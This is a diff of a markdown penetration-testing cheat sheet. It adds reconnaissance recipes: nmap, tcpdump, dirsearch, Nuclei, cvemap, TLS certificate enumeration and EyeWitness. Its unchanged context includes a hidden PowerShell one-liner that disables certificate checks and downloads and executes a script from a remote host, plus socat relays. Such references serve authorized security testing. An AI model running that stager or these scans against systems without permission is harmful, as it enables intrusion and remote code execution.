@@ -16,13 +16,29 @@ run -j
 powershell.exe -nop -w hidden -c [System.Net.ServicePointManager]::ServerCertificateValidationCallback={$true};$g=new-object net.webclient;$g.proxy=[Net.WebRequest]::GetSystemWebProxy();$g.Proxy.Credentials=[Net.CredentialCache]::DefaultCredentials;IEX $g.downloadstring('https://192.168.0.1:8443/ps');
 ```
 
+
+## Network Mask
+```sh
+apt install whatmask
+whatmask 10.0.0.22/25
+```
+```python
+import ipaddress
+print(list(ipaddress.ip_network("192.168.0.22/28", False).hosts()))
+```
+
+
 ## Traffic
 ```sh
 # Monitor
-tcpdump -vv -i eth0 port not 22
+tcpdump -A -i eth0 port not 22  # HTTP
+tcpdump -AX -i eth0 port not 22
 
 # Find PID from listening network port
 ss -pet | egrep $PORT
+
+# Known services on port
+https://www.speedguide.net/port.php?port=$PORT
 ```
 
 
@@ -38,13 +54,70 @@ socat TCP-LISTEN:2224,su=nobody,fork,reuseaddr TCP-CONNECT:127.0.0.1:2223
 
 ## Services
 ```
-db_nmap -T4 -p- -sV -sC -O -v -n --open --max-hostgroup 4 -oA nmap.tcp -iL hosts.txt
-db_nmap -T4 -p1-1000 -sU -sV -sC -v -n --open --max-hostgroup 4 -oA nmap.udp -iL hosts.txt
+db_nmap -T4 -p- -sV -sC -O -v -n -Pn --open --max-hostgroup 4 -oX nmap.tcp.xml -iL hosts.txt
+db_nmap -T4 -p1-1000 -sU -sV -sC -v -n -Pn --open --max-hostgroup 4 -oX nmap.udp.xml -iL hosts.txt
 ```
 
-## SSL/TLS versions
+## Text-based web
+```sh
+apt install w3m
+curl -Lk https://url | w3m -dump -T text/html
 ```
+
+## Spider
+```sh
+wget https://github.com/s0rg/crawley/releases/download/v1.7.10/crawley_v1.7.10_linux_x86_64.tar.gz \
+    && tar xvf crawley_v1.7.10_linux_x86_64.tar.gz crawley
+./crawley -depth -1 -skip-ssl -headless -all https://url | tee sitemap.txt
+```
+
+## Dirs
+```sh
+pip3 install dirsearch
+dirsearch --no-color --random-agent --full-url -x 404 --timeout 3 --threads 3 --max-rate 30 -u https://url
+find reports -iname '*.txt' | xargs cat | egrep 'https?://.*' | egrep -v '^(#|404) ' > dirs.txt
+```
+
+## Nuclei
+```sh
+# https://github.com/projectdiscovery/nuclei/releases
+wget https://github.com/projectdiscovery/nuclei/releases/download/v3.3.4/nuclei_3.3.4_linux_amd64.zip \
+    && unzip nuclei_3.3.4_linux_amd64.zip
+# https://github.com/projectdiscovery/nuclei-templates/releases
+wget https://github.com/projectdiscovery/nuclei-templates/archive/refs/tags/v10.0.1.tar.gz \
+    && tar xvf v10.0.1.tar.gz
+
+./nuclei -duc -ni -v -timeout 3 -rl 20 -c 4 -retries 0 -follow-redirects -max-redirects 5 -project-path ./nuc -je ./nuc.json -o ./nuc.txt -store-resp-dir ./nuc/cache -t templates/http/technologies -l urls.txt
+```
+
+## CVEs
+```sh
+# https://github.com/projectdiscovery/cvemap/releases/
+wget https://github.com/projectdiscovery/cvemap/releases/download/v0.0.7/cvemap_0.0.7_linux_amd64.zip \
+    && unzip cvemap_0.0.7_linux_amd64.zip
+
+# Get apikey at https://cloud.projectdiscovery.io
+./cvemap -auth
+./cvemap -duc -q weblogic
+
+
+# CVE details
+https://www.cvedetails.com/cve/CVE-2024-xxxxx
+```
+
+
+## Transport Layer Security (TLS)
+```bash
+# SSL/TLS Versions
 sslscan --no-ciphersuites --no-fallback --no-renegotiation --no-compression --no-heartbleed --no-cipher-details --no-groups --no-sigs --bugs --verbose --xml=sslscan.xml --targets=sslscan.targets.txt
+
+# TLS cert signed for domains
+target="domain.com:443"; echo \
+    | openssl s_client -showcerts -connect $target 2>/dev/null \
+    | openssl x509 -inform pem -noout -text \
+    | egrep -o 'DNS:.*' \
+    | sed 's/, /\n/g' \
+    | sed 's/DNS://g'
 ```
 
 ## Sniper
@@ -55,7 +128,11 @@ sniper -w workspace -f /root/hosts.txt -m airstrike
 sniper -w workspace -f /root/hosts.txt -m nuke
 ```
 ## EyeWitness
+```sh
+apt install eyewitness
+eyewitness --web -d ewout -f urls.txt && mv ewout/screens . && rm -rf ewout
 ```
+```sh
 git clone https://github.com/ChrisTruncer/EyeWitness
 EyeWitness/EyeWitness.py --active-scan --prepend-https --web -f http_hosts.txt 
 ```
